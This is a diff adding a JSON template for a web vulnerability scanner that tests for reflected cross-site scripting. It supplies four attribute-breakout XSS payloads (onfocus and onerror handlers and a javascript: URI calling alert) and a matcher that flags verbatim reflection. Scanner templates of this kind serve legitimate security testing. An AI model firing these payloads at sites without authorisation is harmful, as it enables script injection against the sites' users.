@@ -1,0 +1,12 @@
+{
+  "id": "xss-attribute-breakout",
+  "type": "fuzz", "attack": "params", "vuln_type": "xss",
+  "info": {"name": "Reflected XSS (quebra de atributo)", "severity": "high", "type": "xss",
+           "description": "Payloads que escapam de contexto de atributo HTML.",
+           "tags": ["xss", "injection", "fuzz"]},
+  "payloads": [
+    "geas\" autofocus onfocus=alert(1) x=\"", "geas' autofocus onfocus=alert(1) x='",
+    "geas\"><img src=x onerror=alert(1)>", "geasjavascript:alert(1)"],
+  "matchers_condition": "or",
+  "matchers": [{"type": "word", "part": "body", "words": ["{{payload}}"], "case_sensitive": true}]
+}
